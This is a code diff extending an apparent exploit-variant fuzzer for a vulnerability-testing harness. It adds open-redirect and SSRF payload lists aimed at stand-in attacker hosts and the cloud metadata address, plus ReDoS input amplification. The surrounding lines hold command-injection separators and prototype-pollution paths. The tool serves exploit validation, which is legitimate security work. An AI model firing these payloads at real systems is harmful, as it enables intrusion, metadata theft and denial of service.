@@ -77,6 +77,101 @@ CMD_SEPARATORS = ["; touch PWNED", "&& touch PWNED", "| touch PWNED", "$(touch P
                   "\ntouch PWNED", "\r\ntouch PWNED", "; touch${IFS}PWNED", "|| touch PWNED", "& touch PWNED &",
                   "'; touch PWNED; '", "\"; touch PWNED; \"", "--help; touch PWNED"]
 
+# host-agnostic open-redirect / SSRF payloads (no loopback literal required in the PoC)
+REDIRECT_HOSTS = ["attacker.example", "evil.example", "127.0.0.1", "localhost", "169.254.169.254", "[::1]"]
+REDIRECT_PAYLOADS = [
+    "//{h}", "//{h}/", "/\\{h}", "\\/\\/{h}", "/%2f{h}", "/%5c{h}", "https://{h}", "http://{h}",
+    "https:/{h}", "https:{h}", "////{h}", "/.{h}", "//{h}%2f..", "//{h}@trusted.example",
+    "https://trusted.example@{h}", "//google.com@{h}", "/%09/{h}", "//{h}#trusted.example",
+    "//{h}?trusted.example", "http://{h}\t.trusted.example",
+]
+
+
+def _urlish(s: str) -> bool:
+    return isinstance(s, str) and 0 < len(s) < 4096 and ("/" in s or "://" in s or "." in s)
+
+
+def _host_component(s: str):
+    try:
+        u = urllib.parse.urlsplit(s if "://" in s else "//" + s.lstrip("/"))
+        return u.hostname
+    except ValueError:
+        return None
+
+
+def _redirect_variants(s: str):
+    """Open-redirect / allowlist-bypass payloads, independent of the PoC's literal host."""
+    seen = set()
+    for h in REDIRECT_HOSTS:
+        for p in REDIRECT_PAYLOADS:
+            v = p.replace("{h}", h)
+            if v not in seen:
+                seen.add(v)
+                yield v
+    # structural smuggling: keep the PoC's real target host, move an allowed token elsewhere
+    if "?" in s:
+        base, _, q = s.partition("?")
+        for v in (base + "#" + q, base + "/" + q, base + ";" + q, base + "?x=" + q,
+                  base + "?" + q + "&" + q, base + "#/" + q, base + "?url=//" + q):
+            if v not in seen:
+                seen.add(v); yield v
+    for sep in ("?url=", "?u=", "?next=", "?redirect=", "?dest=", "?to=", "?returnUrl="):
+        if sep in s:
+            for alt in ("#url=", "&url=", "/", "?url=https://", "?url=//"):
+                v = s.replace(sep, alt, 1)
+                if v not in seen:
+                    seen.add(v); yield v
+    if "://" in s:
+        scheme, _, rest = s.partition("://")
+        for v in (scheme + ":///" + rest, scheme + "://" + rest.upper()):
+            if v not in seen:
+                seen.add(v); yield v
+
+
+def _repeat_core(s: str):
+    """(char, run-length) of the longest single-character run in s."""
+    best_ch, best = "", 0
+    i = 0
+    while i < len(s):
+        j = i
+        while j < len(s) and s[j] == s[i]:
+            j += 1
+        if j - i > best:
+            best_ch, best = s[i], j - i
+        i = j
+    return best_ch, best
+
+
+def _redos_pump(s: str, max_bytes: int):
+    """Amplify the repeated core of a ReDoS seed, keeping surrounding structure.
+
+    Emits runs of several lengths spanning up to the oracle's byte ceiling, plus a
+    few alternate fill characters. Catastrophic backtracking is super-linear, so
+    length variants that differ from the PoC still exceed the time threshold while
+    proving the effect oracle is not keyed to one exact byte string.
+    """
+    outs = []
+    ch, rl = _repeat_core(s)
+    if not ch or rl < 3:
+        if 0 < len(s) < max_bytes:                 # no single-char run: repeat whole seed
+            reps = max(2, (max_bytes - 1) // len(s))
+            outs.append((s * reps)[: max_bytes - 1])
+        return outs
+    pos = s.index(ch * rl)
+    prefix, suffix = s[:pos], s[pos + rl:]
+    room = max_bytes - len(prefix) - len(suffix) - 1
+    if room < 8:
+        return outs
+    sizes = sorted({min(room, v) for v in (rl, room, room // 2, (room * 3) // 4, 40000, 8000)
+                    if 8 <= min(room, v)})
+    for n in sizes:                                 # same fill char, several lengths
+        outs.append(prefix + ch * n + suffix)
+    big = min(room, max(rl, (room * 3) // 4))
+    for fill in ("b", "0", "."):                    # alternate fills at a known-triggering length
+        if fill != ch:
+            outs.append(prefix + fill * big + suffix)
+    return outs
+
 
 def _string_leaves(v, path=()):
     if isinstance(v, str):
@@ -157,8 +252,13 @@ PP_PATHS = ["__proto__.{k}", "constructor.prototype.{k}", "__proto__[{k}]", "[\"
             "a.__proto__.{k}", "constructor[prototype][{k}]", "__proto__/{k}", "constructor/prototype/{k}"]
 
 
-def mutants(poc: dict, vuln_class: str, entries: list[str] | None = None, limit: int = 400) -> list[dict]:
-    """Generate candidate variant exploits from a PoC (pure data -> pure data)."""
+def mutants(poc: dict, vuln_class: str, entries: list[str] | None = None, limit: int = 400,
+            max_input_bytes: int = 100000) -> list[dict]:
+    """Generate candidate variant exploits from a PoC (pure data -> pure data).
+
+    ``max_input_bytes`` is the size ceiling the target accepts (from the task's
+    oracle, when known); ReDoS amplification stays at or below it so pumped
+    variants are valid rather than rejected for being oversized."""
     args = poc.get("args", [])
     out: list[dict] = []
     seen = set()
@@ -197,7 +297,15 @@ def mutants(poc: dict, vuln_class: str, entries: list[str] | None = None, limit:
                     add(_set(args, path, s.replace(old, new)))
     if "ssrf" in cls or "redirect" in cls:
         for path, s in leaves:
-            for h in SSRF_HOSTS:
+            if not _urlish(s):
+                continue
+            for v in _redirect_variants(s):            # host-agnostic open-redirect / allowlist-bypass
+                add(_set(args, path, v))
+            h0 = _host_component(s)                     # swap the URL's host component wholesale
+            if h0 and len(h0) > 1:
+                for nh in SSRF_HOSTS + REDIRECT_HOSTS:
+                    add(_set(args, path, s.replace(h0, nh, 1)))
+            for h in SSRF_HOSTS:                        # original loopback-literal swaps
                 for loop in ("127.0.0.1", "localhost"):
                     if loop in s:
                         add(_set(args, path, s.replace(loop, h)))
@@ -211,14 +319,17 @@ def mutants(poc: dict, vuln_class: str, entries: list[str] | None = None, limit:
             for sep in CMD_SEPARATORS:
                 add(_set(args, path, base + sep))
     if "redos" in cls or "dos" in cls:
+        mib = max(16, int(max_input_bytes or 100000))
         for path, s in leaves:
             for factor in (2, 4, 8):
-                if 8 <= len(s) * factor <= 20000:
+                if 8 <= len(s) * factor <= min(20000, mib):
                     add(_set(args, path, s * factor))
-            if len(s) > 4:
+            if len(s) > 4 and 3 * (len(s) // 2) + 1 <= mib:
                 mid = len(s) // 2
                 for c in ("!", "\x00", " ", "@", "a", "\n"):
                     add(_set(args, path, s[:mid] * 3 + c))
+            for pumped in _redos_pump(s, mib):         # amplify the repeated core up to the oracle ceiling
+                add(_set(args, path, pumped))
     # entry-point variants: same data, sibling entry points
     for e in entries or []:
         if e != poc["entry"]:
@@ -241,12 +352,13 @@ def split_mutants(cands: list[dict], which: str | None) -> list[dict]:
 
 
 def fuzz(run_one, poc: dict, vuln_class: str, entries: list[str] | None = None, workers: int = 4,
-         limit: int = 400, which: str | None = None) -> dict:
+         limit: int = 400, which: str | None = None, max_input_bytes: int = 100000) -> dict:
     """run_one(exploit) -> Verdict. Returns the exploits that showed the effect.
 
     ``which`` selects a held-out split of the mutation families: None/"all" (every
-    mutant), "train" or "eval" (disjoint halves)."""
-    cands = split_mutants(mutants(poc, vuln_class, entries, limit), which)
+    mutant), "train" or "eval" (disjoint halves). ``max_input_bytes`` is the target's
+    accepted size ceiling (from the task oracle) so ReDoS variants stay valid."""
+    cands = split_mutants(mutants(poc, vuln_class, entries, limit, max_input_bytes), which)
     hits = []
     with ThreadPoolExecutor(max_workers=workers) as ex:
         for e, v in zip(cands, ex.map(run_one, cands)):
